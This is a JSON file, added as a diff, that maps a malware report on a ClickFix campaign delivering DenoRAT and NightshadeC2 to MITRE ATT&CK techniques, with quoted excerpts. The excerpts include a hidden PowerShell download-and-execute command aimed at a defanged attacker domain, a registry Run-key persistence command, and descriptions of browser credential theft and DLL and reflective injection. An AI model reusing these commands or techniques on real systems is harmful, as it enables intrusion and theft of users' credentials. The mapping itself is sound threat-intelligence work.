@@ -1,0 +1,94 @@
+{
+  "techniques": [
+    {
+      "id": "T1204.002",
+      "name": "User Execution: Malicious File",
+      "source_excerpt": "The attack chain begins with a ClickFix-style social engineering lure that convinces the user to run a command from the Windows Run prompt. This leads to an MSI file being downloaded and executed... The ClickFix command used in this attack is shown in the code snippet below. It is responsible for downloading and executing a Microsoft Installer (MSI) file...",
+      "notes": "Classic ClickFix technique abusing Windows Run dialog for initial PowerShell download cradle."
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "source_excerpt": "powershell.exe -WindowStyle Hidden -Command \"iex (wget -UseBasicParsing 'hxxps://cktdpnuwztdn[.]columbnezhjdq[.]com')\" ... Griffin20.ps1 is an AI-generated PowerShell stage whose role is to ensure the Deno runtime is installed and launch Deno... The script first sets PowerShell's execution policy to RemoteSigned...",
+      "notes": "Multiple stages use PowerShell for download, install, persistence, and task execution (exec-ps)."
+    },
+    {
+      "id": "T1218.007",
+      "name": "System Binary Proxy Execution: Msiexec",
+      "source_excerpt": "This leads to an MSI file being downloaded and executed, which writes and launches Griffin20.ps1.",
+      "notes": "MSI used as initial payload delivery vehicle after ClickFix."
+    },
+    {
+      "id": "T1547.001",
+      "name": "Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder",
+      "source_excerpt": "Persistence is established by fetching DinDoor (launcher-1) from the C2, writing it to disk, and creating a new registry value in the HKCU Run key through the following PowerShell command: Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name '1330705b' -Value 'conhost.exe --headless \"C:\\Users\\<redacted>\\scoop\\apps\\deno\\current\\deno.exe\" -A \"C:\\Users\\<redacted>\\AppData\\Roaming\\1330705b.js\"' -Force",
+      "notes": "HKCU Run key with obfuscated name and conhost --headless + deno.exe -A."
+    },
+    {
+      "id": "T1059.007",
+      "name": "Command and Scripting Interpreter: JavaScript",
+      "source_excerpt": "DinDoor, also known internally as \"launcher-1\", is a tiny eval-loop that fetches launcher-2... DenoRAT, also known as \"main\" internally, is a sophisticated Remote Access Trojan (RAT) and information stealer comprised of more than 10,000 lines of Deno-JavaScript based code... uses Deno's Foreign Function Interface (FFI)...",
+      "notes": "Heavy abuse of Deno JS runtime for loaders, RAT, and stagers via eval and import."
+    },
+    {
+      "id": "T1071.001",
+      "name": "Application Layer Protocol: Web Protocols",
+      "source_excerpt": "DenoRAT supports both WebSocket and HTTP polling for communication with its C2 server. In this instance, DenoRAT uses HTTP... endpoints: /health, /user, /message-event... Authorization to the C2 uses a hard-coded JWT...",
+      "notes": "HTTP with JWT bearer-style auth for registration, tasking, and exfil. C2 domains webstizkgao.com etc."
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "source_excerpt": "deno run -A to fetch and execute the remote launcher... DinDoor... fetches launcher-2... DenoRAT ultimately functioned as a loader for NightshadeC2, receiving a task from the C2 that launched a Python-based in-memory loader...",
+      "notes": "Multiple stages downloaded via Deno fetch or PowerShell wget/iex and C2 tasks."
+    },
+    {
+      "id": "T1055.001",
+      "name": "Process Injection: Dynamic-link Library Injection",
+      "source_excerpt": "DenoRAT can bypass App-Bound Encryption (ABE) in Chromium browsers by injecting a C2-supplied DLL... Inject DLL using VirtualAllocEx, WriteProcessMemory, VirtualProtectEx... and CreateRemoteThread. Use ChromElevator... MITRE ATT&CK: T1055.001",
+      "notes": "Capability present in DenoRAT (not observed in this specific incident as NightshadeC2 handles ABE); explicitly mapped by source."
+    },
+    {
+      "id": "T1555.003",
+      "name": "Credentials from Password Stores: Credentials from Web Browsers",
+      "source_excerpt": "stealer task: Steal browser data (chromium/gecko), credit cards, cookies, credentials, crypto wallets, password managers, Telegram/Discord tokens... Targeted Browser Extensions [long list of password managers, MFA, crypto wallets]... NightshadeC2 ... handling App-Bound Encryption (ABE) decryption itself...",
+      "notes": "Both DenoRAT stealer module and NightshadeC2 target browsers and extensions."
+    },
+    {
+      "id": "T1620",
+      "name": "Reflective Code Loading",
+      "source_excerpt": "The Python loader allocates a RW page via VirtualAlloc and memcpys a x64 reflective PE loader into it... Decrypts using AES-256-CBC with key SHA-256(\"MoscauHighSmoke\")... The shellcode maps the PE by VirtualAlloc + section copy, fixes IAT using DJB2 API-hash resolution, patches the process's PEB LDR entry and image base for evasion, and jumps to the PE's AddressOfEntryPoint.",
+      "notes": "NightshadeC2 loaded reflectively into the Python process memory with PEB manipulation."
+    },
+    {
+      "id": "T1005",
+      "name": "Data from Local System",
+      "source_excerpt": "sysinfo task: Collect and exfiltrate host info: username, hostname, domain, OS, AV, CPU, RAM, admin rights... fs-list-drives, fs-list-dir, fs-download... screenshot... stealer...",
+      "notes": "Broad collection via DenoRAT tasks."
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "source_excerpt": "sysinfo ... host info: username, hostname, domain, OS, AV, CPU, RAM, admin rights... Anti-Virus Enumeration [directory checks for Defender, Kaspersky, ESET, CrowdStrike, SentinelOne, etc.]",
+      "notes": "Explicit AV product path enumeration during sysinfo."
+    },
+    {
+      "id": "T1057",
+      "name": "Process Discovery",
+      "source_excerpt": "Enumerate processes: chrome.exe, msedge.exe, brave.exe... using CreateToolhelp32Snapshot, Process32First... Terminate matching processes...",
+      "notes": "For ABE bypass injection prep."
+    },
+    {
+      "id": "T1113",
+      "name": "Screen Capture",
+      "source_excerpt": "screenshot: Capture desktop screenshot as base64 JPEG using user32/gdi32",
+      "notes": "DenoRAT task."
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "source_excerpt": "DenoRAT receives an exec-ps task containing PowerShell code that downloads a self-contained Python archive and reflective PE loader named install.pyc... The Python loader...",
+      "notes": "Python used for the final NightshadeC2 reflective loader stage."
+    }
+  ]
+}
